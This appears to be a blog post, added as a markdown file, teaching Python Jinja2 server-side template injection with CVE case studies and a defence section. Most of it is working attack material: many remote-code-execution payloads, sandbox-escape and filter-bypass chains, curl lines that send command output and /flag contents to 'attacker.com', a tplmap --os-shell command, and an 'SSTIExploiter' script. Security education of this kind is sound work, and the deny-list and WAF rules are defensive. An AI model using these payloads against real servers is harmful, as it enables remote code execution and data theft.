@@ -1,0 +1,748 @@
+---
+title: 'A Complete Guide to Python SSTI Vulnerabilities'
+description: 'A comprehensive guide to the root causes, exploitation techniques, and defense strategies for Python Server-Side Template Injection (SSTI) vulnerabilities, helping developers understand and mitigate these security risks.'
+pubDate: 2025-11-12
+author: 'Sh3nL1n'
+cover: '../../posts/ssti/assets/cover.png'
+recommend: true
+tags: ['Security', 'Python', 'SSTI']
+license: 'CC-BY-NC-SA-4.0'
+---
+## 1. What Is SSTI?
+
+**SSTI (Server-Side Template Injection)** is a web security vulnerability in which an attacker injects malicious template syntax into a server-side template engine, tricking the server into executing unintended expressions or commands.
+
+In web development, template engines decouple presentation markup from business data and application logic, improving code reusability and developer productivity. Because the server evaluates templates against runtime data before returning the rendered HTML response, personalized pages can be generated dynamically for specific users or request parameters—making unsafe template construction a high-impact attack surface.
+
+## 2. Python Flask and Jinja2 Basics
+
+### Overview of Flask
+
+Flask is a lightweight Python web application framework that uses **Jinja2** as its default template engine.
+
+#### Quick Flask Setup
+
+Bash
+
+```
+# Install virtualenv
+pip install virtualenv
+# Create a virtual environment
+virtualenv venv
+# Activate the environment
+./venv/Scripts/activate.bat
+# Install Flask
+pip install flask
+```
+
+#### Minimal Example
+
+Python
+
+```
+from flask import Flask
+app = Flask(__name__)
+
+@app.route('/')
+def hello_world():
+    return 'Hello World!'
+
+if __name__ == '__main__':
+    app.run()
+```
+
+### Jinja2 Template Syntax
+
+Jinja2 uses the following delimiters when rendering templates:
+
+* **`{{}}`**: Evaluates the enclosed expression and outputs its result
+
+Python
+
+```
+{{3*4}}  # Evaluates to 12
+```
+
+* **`{%%}`**: Declares variables or control-flow blocks (conditionals and loops)
+
+Python
+
+```
+{% set s = 'Tuzk1' %}  # Declare a variable
+{% if var is true %}Tuzk1{%endif%}  # Conditional statement
+{% for i in range(3) %}Tuzk1{%endfor%}  # Loop statement
+```
+
+* **`{##}`**: Template comments
+
+## 3. Root Cause of SSTI Vulnerabilities
+
+### How the Vulnerability Arises
+
+The root cause of SSTI is straightforward: **the server concatenates or formats user-controlled input directly into a template string before rendering it**, causing the template engine to parse and execute attacker-supplied directives as code rather than data.
+
+### Code Comparison
+
+#### Vulnerable Code
+
+Python
+
+```
+from flask import Flask, request, render_template_string
+app = Flask(__name__)
+
+@app.route('/')
+def index():
+    name = request.args.get('name', default='guest')
+    t = '''
+        <html>
+            <h1>Hello %s</h1>
+        </html>
+        ''' % (name)
+    # Render the concatenated string directly as a template
+    return render_template_string(t)
+
+app.run()
+```
+
+When `{{10-1}}` is passed as the parameter, Jinja2 evaluates the injected expression rather than treating it as plain text—the hallmark of an SSTI vulnerability.
+
+#### Secure Code
+
+Python
+
+```
+from flask import Flask, request, render_template
+app = Flask(__name__)
+
+@app.route('/')
+def index():
+    name = request.args.get('name', default='guest')
+    # Render the template safely by passing variables instead of string concatenation
+    return render_template('index.html', name=name)
+
+app.run()
+```
+
+**Key difference**: `render_template` (or passing user input as named context variables) treats the string strictly as data and **auto-escapes** it, whereas concatenating user input into `render_template_string` causes Jinja2 to compile and execute the user-supplied text as template syntax.
+
+## 4. Exploitation Techniques
+
+### General Exploitation Workflow
+
+The standard methodology for escalating Python SSTI to Remote Code Execution (RCE) follows five steps:
+
+1. Start from an accessible built-in Python object (such as `[]` or `""`)
+2. Traverse its class hierarchy up to the root `object` class
+3. Enumerate all loaded subclasses via `object`
+4. Locate a gadget subclass capable of command execution, file access, or module import
+5. Invoke methods on that subclass—or reach dangerous modules through its `__globals__` namespace
+
+### Common Python Magic Attributes and Methods
+
+| **Attribute / Method** | **Purpose** |
+| --- | --- |
+| `__class__` | Returns the class to which an object belongs |
+| `__base__` | Returns the direct base class of a class |
+| `__bases__` | Returns a tuple of a class's immediate base classes |
+| `__mro__` | Returns the Method Resolution Order (MRO) tuple of a class |
+| `__subclasses__` | Returns the list of all currently loaded subclasses |
+| `__globals__` | Returns the global namespace dictionary (modules, functions, variables) of a function |
+| `__builtins__` | Accesses Python's built-in functions and objects |
+| `__import__` | Dynamically imports a Python module by name |
+
+### Discovering Exploitable Subclasses
+
+Python
+
+```
+# Get the class of the object
+''.__class__  # <class 'str'>
+
+# Get the base class
+''.__class__.__base__  # <class 'object'>
+
+# List all subclasses
+''.__class__.__base__.__subclasses__()
+```
+
+Commonly abused gadget classes include:
+
+* `linecache`
+* `os._wrap_close`
+* `subprocess.Popen`
+* `warnings.catch_warnings`
+
+### Common Payload Construction
+
+#### RCE Command Execution
+
+Python
+
+```
+# Obtain eval via warnings.catch_warnings and __builtins__
+{{[].__class__.__base__.__subclasses__()[138].__init__.__globals__['__builtins__'].eval("__import__('os').popen('whoami').read()")}}
+
+# Exploit via the os._wrap_close class
+{{"".__class__.__base__.__subclasses__()[128].__init__.__globals__.popen('whoami').read()}}
+
+# Exploit via the subprocess.Popen class
+{{''.__class__.__base__.__subclasses__()[479]('whoami',shell=True,stdout=-1).communicate()[0].strip()}}
+```
+
+#### File Reading and Writing
+
+Python
+
+```
+# Read files in Python 2 using the file class
+{{[].__class__.__base__.__subclasses__()[40]('/etc/passwd').read()}}
+
+# Generic file reading
+{% for c in [].__class__.__base__.__subclasses__() %}
+{% if c.__name__=='catch_warnings' %}
+{{ c.__init__.__globals__['__builtins__'].open('filename', 'r').read() }}
+{% endif %}{% endfor %}
+```
+
+### Advanced Payload Techniques
+
+#### 1. Bypassing the Sandbox via the `attr` Filter
+
+**CVE-2025-27516** highlighted a critical Jinja2 sandbox escape technique leveraging the `attr` filter:^[7](https://nvd.nist.gov/vuln/detail/CVE-2025-27516#:~:text=Jinja%27s%20sandbox,in%203.1.6.)^^[8](https://www.cvedetails.com/cve/CVE-2025-27516/#:~:text=Jinja%27s%20sandbox,in%203.1.6.)^
+
+Python
+
+```
+# Traditional sandboxes intercept direct str.format calls
+# However, the |attr filter can retrieve a reference to the format method
+{{ ''|attr('format')('Hello {}', 'World') }}
+
+# Bypass the sandbox with attr to execute commands
+{{ ''|attr('__class__')|attr('__base__')|attr('__subclasses__')()|attr('__getitem__')(128)|attr('__init__')|attr('__globals__')|attr('__getitem__')('popen')('whoami')|attr('read')() }}
+```
+
+#### 2. Exploiting Stored `str.format` References
+
+**CVE-2024-56326** demonstrated how storing and invoking a reference to a string's `format` method could escape Jinja2's sandbox checks:^[3](https://www.cvedetails.com/cve/CVE-2024-56326/#:~:text=Jinja%27s%20sandbox,calls%20it.)^
+
+Python
+
+```
+# Store a reference to a malicious format method
+{% set evil = '{0.__init__.__globals__[__builtins__][__import__]("os").system("whoami")}'.__format__ %}
+# Invoke it via a filter
+{{ evil(''.__class__.__base__.__subclasses__()[128]) }}
+```
+
+#### 3. Dual Control of Template Filename and Content
+
+**CVE-2024-56201** showed how an attacker controlling both a template's filename and its contents could bypass Jinja2 sandbox protections during compilation:^[2](https://nvd.nist.gov/vuln/detail/cve-2024-56201#:~:text=Jinja%20is,is%20used.)^
+
+Python
+
+```
+# Inject code by controlling the template filename
+# Filename: ../../../{{7*7}}.html
+# Content: malicious template payload
+{% include request.args.file %}  # Can lead to arbitrary code execution
+```
+
+### Obfuscation and Encoding Techniques
+
+#### 1. String Concatenation Obfuscation
+
+Python
+
+```
+# Concatenate strings using the tilde (~) operator
+{% set a = 'po' %}
+{% set b = 'pen' %}
+{{ ''.__class__.__base__.__subclasses__()[128].__init__.__globals__[a~b]('whoami').read() }}
+
+# Concatenate strings using join
+{% set cmd = ['ca','t',' ','/f','lag']|join %}
+{{ ''.__class__.__base__.__subclasses__()[128].__init__.__globals__.popen(cmd).read() }}
+```
+
+#### 2. Character Encoding Bypasses
+
+Python
+
+```
+# Hexadecimal encoding
+{% set cmd = '\x77\x68\x6f\x61\x6d\x69' %}  # whoami
+
+# Octal encoding
+{% set cmd = '\167\150\157\141\155\151' %}  # whoami
+
+# Bypass keyword detection with Unicode escape sequences
+{{ ''['\u005f\u005f\u0063\u006c\u0061\u0073\u0073\u005f\u005f'] }}  # __class__
+```
+
+#### 3. Numeric-to-Character Conversion
+
+Python
+
+```
+# Construct strings dynamically using chr
+{% set chr = ().__class__.__bases__[0].__subclasses__()[59].__init__.__globals__.__builtins__.chr %}
+{% set cmd = chr(119)~chr(104)~chr(111)~chr(97)~chr(109)~chr(105) %}  # whoami
+{{ ''.__class__.__base__.__subclasses__()[128].__init__.__globals__.popen(cmd).read() }}
+```
+
+### Built-In Jinja2 Global Gadgets
+
+#### 1. Exploiting the `lipsum` Object
+
+Python
+
+```
+# lipsum is Jinja2's built-in dummy-text generator function
+# It provides direct access to __globals__
+{{ lipsum.__globals__['os'].popen('whoami').read() }}
+{{ lipsum.__globals__.__builtins__.open('/etc/passwd').read() }}
+```
+
+#### 2. Exploiting the `cycler` Object
+
+Python
+
+```
+# cycler is a built-in helper for cycling through values
+{{ cycler.__init__.__globals__.os.popen('whoami').read() }}
+{{ cycler.__init__.__globals__.__builtins__.eval("__import__('os').system('whoami')") }}
+```
+
+#### 3. Exploiting the `joiner` Object
+
+Python
+
+```
+# joiner is a built-in helper for joining strings
+{{ joiner.__init__.__globals__.os.popen('whoami').read() }}
+```
+
+### Sandbox Escape Primitives
+
+#### 1. Abusing Built-In Filters
+
+Python
+
+```
+# Using the map filter
+{{ ''.__class__.__base__.__subclasses__()|map(attribute='__init__')|map(attribute='__globals__')|list|map(attribute='popen')|list }}
+
+# Using the select and reject filters
+{{ ().__class__.__base__.__subclasses__()|select('equalto', 'Popen')|list }}
+```
+
+#### 2. Abusing the `namespace` Object
+
+Python
+
+```
+# Create a namespace object to bypass restrictions
+{% set ns = namespace(a='__cla', b='ss__') %}
+{{ ''|attr(ns.a~ns.b) }}  # Equivalent to ''.__class__
+```
+
+#### 3. Abusing `with` Blocks
+
+Python
+
+```
+# Create a scoped context using a with block
+{% with %}
+  {% set cmd = 'whoami' %}
+  {{ ''.__class__.__base__.__subclasses__()[128].__init__.__globals__.popen(cmd).read() }}
+{% endwith %}
+```
+
+### Blind SSTI and Out-of-Band (OOB) Exfiltration
+
+#### 1. Time-Based Blind SSTI
+
+Python
+
+```
+# Trigger a time delay with sleep
+{% if ''.__class__.__base__.__subclasses__()[128].__init__.__globals__.popen('sleep 5').read() %}{% endif %}
+
+# Conditional check combined with a time delay
+{% if config.SECRET_KEY[0] == 'a' %}
+  {% for i in range(10000000) %}{% endfor %}
+{% endif %}
+```
+
+#### 2. DNS Exfiltration
+
+Python
+
+```
+# Exfiltrate data via DNS queries
+{{ ''.__class__.__base__.__subclasses__()[128].__init__.__globals__.popen('curl http://$(whoami).attacker.com/').read() }}
+
+# Base64-encoded DNS exfiltration
+{{ ''.__class__.__base__.__subclasses__()[128].__init__.__globals__.popen('curl http://attacker.com/$(cat /flag | base64 -w0)').read() }}
+```
+
+#### 3. Error-Based Exfiltration
+
+Python
+
+```
+# Trigger an error to leak sensitive output
+{{ ''.__class__.__base__.__subclasses__()[128].__init__.__globals__['__builtins__']['eval']('1/0') }}
+
+# Exfiltrate data via exception messages
+{{ undefined.variable[config.SECRET_KEY] }}
+```
+
+### Exploitation in Specialized Environments
+
+#### 1. Docker Environments
+
+As illustrated by **CVE-2025-23211**, SSTI inside containerized or Docker Compose deployments often runs with elevated or `root` privileges inside the container:^[1](https://www.cvedetails.com/cve/CVE-2025-23211/#:~:text=Tandoor%20Recipes,in%201.5.24.)^
+
+Python
+
+```
+# Check whether running inside a container
+{{ ''.__class__.__base__.__subclasses__()[128].__init__.__globals__.popen('cat /proc/1/cgroup').read() }}
+
+# Container escape reconnaissance / attempt
+{{ ''.__class__.__base__.__subclasses__()[128].__init__.__globals__.popen('fdisk -l').read() }}
+```
+
+#### 2. Breaking Out of Restricted Builtins
+
+Python
+
+```
+# Recover builtins when __builtins__ has been removed
+{% for c in [].__class__.__base__.__subclasses__() %}
+  {% if c.__name__ == 'catch_warnings' %}
+    {% for b in c.__init__.__globals__.values() %}
+      {% if b.__class__ == {}.__class__ %}
+        {% if 'eval' in b.keys() %}
+          {{ b['eval']('__import__("os").popen("whoami").read()') }}
+        {% endif %}
+      {% endif %}
+    {% endfor %}
+  {% endif %}
+{% endfor %}
+```
+
+## 5. Filter Bypass Techniques in CTFs
+
+### Bypassing Single and Double Quote Filters
+
+Python
+
+```
+# Bypass quote filters by passing values via request parameters
+{{"".__class__.__bases__.__getitem__(0).__subclasses__().pop(128).__init__.__globals__.popen(request.values.rce).read()}}&rce=cat /flag
+
+# Build strings without quotes using chr
+{% set chr=().__class__.__bases__.__getitem__(0).__subclasses__()[59].__init__.__globals__.__builtins__.chr %}
+```
+
+### Bypassing Square Bracket Filters
+
+Python
+
+```
+# Bypass bracket filters using __getitem__() and pop()
+"".__class__.__bases__.__getitem__(0).__subclasses__().pop(128).__init__.__globals__.popen('whoami').read()
+```
+
+### Bypassing Double Underscore Filters
+
+Python
+
+```
+# Bypass double-underscore filters via request parameters
+{{''[request.args.class][request.args.mro][2][request.args.subclasses]()[40]('/etc/passwd').read()}}
+&class=__class__&mro=__mro__&subclasses=__subclasses__
+```
+
+### Bypassing Double Curly Brace Filters
+
+Python
+
+```
+# Bypass double-curly-brace filters using {% print %}
+{%print(''.__class__.__base__.__subclasses__()[138].__init__.__globals__.popen('whoami').read())%}
+```
+
+### Combined Multi-Filter Bypass Example
+
+When quotes, square brackets, underscores, and double curly braces are all filtered simultaneously:
+
+Python
+
+```
+# Combined bypass using getlist and attr
+{%print(flask|attr(request.args.getlist(request.args.l1)|join)|attr(request.args.getlist(request.args.l2)|join)|attr(request.args.getlist(request.args.l3)|join)()|attr(request.args.getlist(request.args.l4)|join)(138)|attr(request.args.getlist(request.args.l5)|join)|attr(request.args.getlist(request.args.l6)|join)).popen(request.args.rce).read()%}
+&l1=a&a=_&a=_&a=class&a=_&a=_
+&l2=b&b=_&b=_&b=base&b=_&b=_
+&l3=c&c=_&c=_&c=subclasses&c=_&c=_
+&l4=d&d=_&d=_&d=getitem&d=_&d=_
+&l5=e&e=_&e=_&e=init&e=_&e=_
+&l6=f&f=_&f=_&f=globals&f=_&f=_
+&rce=whoami
+```
+
+### Summary of Filter Bypasses
+
+| **Filtered Token** | **Bypass Technique** | **Example** |
+| --- | --- | --- |
+| Double underscore `__` | `request` parameters, `attr` filter, string encoding | `request.args.class` |
+| Square brackets `[]` | `__getitem__()`, `pop()` | `.__getitem__(0)` |
+| Quotes `'` / `"` | `request` parameters, `chr()` construction | `request.values.cmd` |
+| Double braces `{{` | Statement blocks `{% print %}` | `{%print(payload)%}` |
+| Blocked keywords | String concatenation, hex / octal / Unicode escapes | Tilde `~` join, hex/Unicode escapes |
+| Dot `.` | `\|attr()` filter, bracket indexing | `\|attr(...)` |
+
+## 6. Defensive Measures
+
+### 1. Code-Level Defenses
+
+**Secure Template Rendering Practices**
+
+Python
+
+```
+# Use Jinja2's SandboxedEnvironment
+from jinja2 import Environment, FileSystemLoader, select_autoescape
+from jinja2.sandbox import SandboxedEnvironment
+
+# Initialize the sandboxed environment
+env = SandboxedEnvironment(
+    loader=FileSystemLoader('templates'),
+    autoescape=select_autoescape(['html', 'xml'])
+)
+
+# Clear or disable dangerous globals
+env.globals = {}
+env.filters = {}
+```
+
+### 2. Hardened Input Validation
+
+Python
+
+```
+import re
+
+def validate_template_input(user_input):
+    # Deny-list keyword check
+    blacklist = [
+        '__class__', '__base__', '__subclasses__',
+        '__globals__', '__import__', 'eval', 'exec',
+        'os', 'subprocess', 'open', 'file'
+    ]
+
+    for keyword in blacklist:
+        if keyword in user_input:
+            raise ValueError(f"Forbidden keyword: {keyword}")
+
+    # Regular-expression pattern check
+    dangerous_patterns = [
+        r'\{\{.*\}\}',  # Jinja2 expressions
+        r'\{%.*%\}',    # Jinja2 statements
+        r'__\w+__',     # Dunder (double-underscore) attributes
+    ]
+
+    for pattern in dangerous_patterns:
+        if re.search(pattern, user_input):
+            raise ValueError("Potentially dangerous pattern detected")
+
+    return user_input
+```
+
+### 3. WAF Rule Configuration
+
+Plaintext
+
+```
+# Sample Nginx WAF rule
+location / {
+    # Block common SSTI patterns
+    if ($args ~* "(__class__|__base__|__subclasses__|__import__|eval|exec)") {
+        return 403;
+    }
+
+    if ($request_body ~* "(\{\{|\{%|__\w+__)") {
+        return 403;
+    }
+}
+```
+
+### 4. Defense-in-Depth Strategy
+
+1. **Never concatenate untrusted input into template strings**: Pass user data strictly as template context arguments
+2. **Prefer safe rendering APIs**: Use static template files with `render_template` rather than dynamically assembled `render_template_string` calls
+3. **Validate and sanitize inputs**: Enforce strict allow-lists on user-supplied fields where feasible
+4. **Apply the principle of least privilege**: Run web workers under minimally privileged OS accounts and restricted filesystem/network scopes
+5. **Isolate template execution**: Use patched versions of `SandboxedEnvironment` when user-customizable templates are genuinely required by business logic
+
+## 7. Real-World SSTI Case Studies
+
+### Recent CVEs
+
+The following real-world disclosures demonstrate how SSTI continues to surface across modern production applications and AI workflows:
+
+**CVE-2025-49619** — Skyvern SSTI Vulnerability^[13](https://www.cvedetails.com/cve/CVE-2025-49619/#:~:text=CVE-2025-49619%20%3A,v2%20Block.)^^[12](https://nvd.nist.gov/vuln/detail/CVE-2025-49619#:~:text=Skyvern%20through,v2%20Block.)^
+
+* Affected versions: Skyvern 0.1.85 and earlier
+* Vulnerable component: `Prompt` fields inside workflow blocks (such as the Navigation v2 Block)
+* Impact: Authenticated attackers can inject malicious Jinja2 expressions to achieve arbitrary command execution
+
+**CVE-2025-25362** — Spacy-LLM SSTI Vulnerability^[5](https://www.cvedetails.com/cve/CVE-2025-25362/#:~:text=A%20Server-Side,template%20field.)^
+
+* Affected version: Spacy-LLM v0.7.2
+* Root cause: Unsanitized user input passed directly into template fields
+* Impact: Arbitrary code execution via crafted template payloads
+
+**CVE-2024-22722** — Form Tools SSTI Vulnerability^[4](https://www.cvedetails.com/cve/CVE-2024-22722/#:~:text=Server%20Side,the%20application.)^
+
+* Affected version: Form Tools 3.1.1
+* Vulnerable component: `Group Name` field in the Add Form workflow
+* Impact: Allows attackers to execute arbitrary OS commands on the server
+
+**CVE-2024-32651** — changedetection.io SSTI Vulnerability^[11](https://www.cvedetails.com/cve/CVE-2024-32651/#:~:text=There%20is,reverse%20shell.)^^[6](https://nvd.nist.gov/vuln/detail/CVE-2024-32651#:~:text=There%20is,server%20machine.)^
+
+* Affected component: changedetection.io
+* Vulnerability class: Server-Side Template Injection in Jinja2 notification/content templates
+* Impact: Remote command execution enabling full system compromise or reverse-shell access
+
+## 8. SSTI Across Other Template Engines
+
+Although this guide focuses on Python and Jinja2, SSTI occurs across virtually every major server-side template ecosystem:
+
+### Twig (PHP)
+
+Twig is one of PHP's most widely deployed template engines and has been at the center of high-profile WordPress plugin vulnerabilities:^[9](https://www.csoonline.com/article/3497490/critical-plugin-flaw-opens-over-a-million-wordpress-sites-to-rce-attacks.html#:~:text=%E2%80%9CSpecifically%2C%20the,injection%20%28SSTI%29.%E2%80%9D)^^[10](https://thehackernews.com/2024/08/critical-wpml-plugin-flaw-exposes.html#:~:text=%22Specifically%2C%20the,researcher%20said.)^
+
+* **WPML Plugin Vulnerability**: Exposed over one million WordPress sites to RCE due to unsanitized input reaching Twig rendering
+* Root cause: Shortcode content was rendered through Twig templates without proper input sanitization or sandboxing
+
+### Cross-Language SSTI Probing
+
+Python
+
+```
+# Polyglot / cross-engine SSTI probe payloads
+{{7*7}}          # Expected output: 49
+${7*7}           # Expected output: 49
+<%= 7*7 %>       # Expected output: 49
+${{7*7}}         # Expected output: 49
+#{7*7}           # Expected output: 49
+```
+
+## 9. Automated Testing and Tooling
+
+### Automated Assessment Tools
+
+**tplmap** — Automated SSTI detection and assessment utility
+
+Bash
+
+```
+# Installation
+git clone https://github.com/epinna/tplmap
+cd tplmap
+
+# Basic usage
+python tplmap.py -u "http://target.com/page?name=*"
+
+# Specify the target template engine
+python tplmap.py -u "http://target.com/page?name=*" -e Jinja2
+
+# Execute an interactive OS command shell
+python tplmap.py -u "http://target.com/page?name=*" --os-shell
+```
+
+### Custom Detection and Verification Script
+
+Python
+
+```
+#!/usr/bin/env python3
+# Automated SSTI exploitation helper script
+
+import requests
+import sys
+
+class SSTIExploiter:
+    def __init__(self, url):
+        self.url = url
+        self.payloads = {
+            'basic': "{{7*7}}",
+            'rce': "{{''.__class__.__base__.__subclasses__()[128].__init__.__globals__.popen('COMMAND').read()}}",
+            'lipsum': "{{lipsum.__globals__['os'].popen('COMMAND').read()}}",
+            'attr': "{{''|attr('__class__')|attr('__base__')|attr('__subclasses__')()|attr('__getitem__')(128)|attr('__init__')|attr('__globals__')|attr('__getitem__')('popen')('COMMAND')|attr('read')()}}",
+        }
+
+    def test_vulnerability(self):
+        """Test whether an SSTI vulnerability exists"""
+        test_payload = self.payloads['basic']
+        response = requests.get(self.url, params={'input': test_payload})
+        if '49' in response.text:
+            print("[+] SSTI vulnerability detected!")
+            return True
+        return False
+
+    def execute_command(self, command, method='rce'):
+        """Execute a system command"""
+        payload = self.payloads[method].replace('COMMAND', command)
+        response = requests.get(self.url, params={'input': payload})
+        return response.text
+
+    def find_subclass_index(self, class_name):
+        """Find the index of a specific subclass"""
+        payload = "{{''.__class__.__base__.__subclasses__()}}"
+        response = requests.get(self.url, params={'input': payload})
+        # Parse the response to locate the target class index
+        if class_name in response.text:
+            # Implement index-lookup logic here
+            pass
+
+if __name__ == "__main__":
+    exploiter = SSTIExploiter(sys.argv[1])
+    if exploiter.test_vulnerability():
+        result = exploiter.execute_command('id')
+        print(result)
+```
+
+## 10. Vulnerability Discovery Methodology
+
+### 1. Black-Box Testing Workflow
+
+1. **Fingerprint the template engine**
+   * Send arithmetic probes such as `{{7*7}}` and `${7*7}`
+   * Send syntax-error probes such as `{{7*'7'}}`
+   * Inspect rendered results or stack traces to identify the underlying engine
+2. **Confirm code/expression evaluation**
+   * Verify basic arithmetic evaluation
+   * Test string operations and filters
+   * Test attribute access and method invocation
+3. **Assess impact and privilege boundaries**
+   * Enumerate accessible objects, classes, and methods
+   * Check whether sandbox protections are active and up to date
+   * Verify whether dangerous functions or OS primitives are reachable
+
+### 2. Source-Code Auditing Checklist
+
+Focus reviews on the following high-risk patterns:
+
+* Calls to `render_template_string()` or `Template(...).render()`
+* String concatenation, `%`-formatting, or f-strings feeding directly into templates
+* User-editable dynamic email, notification, or prompt templates
+* Custom Jinja2 filters, globals, and context processors registered on the environment
+
+## Conclusion
+
+Python SSTI remains both a classic CTF challenge category and a recurring real-world vulnerability class—especially as modern automation and LLM frameworks increasingly use Jinja2 to render user-configurable prompt and workflow templates. Mastering how Python's object model interacts with template evaluation helps security practitioners evaluate filter efficacy realistically, while reminding developers why strict separation between template code and untrusted user data—backed by layered defense in depth—is indispensable.
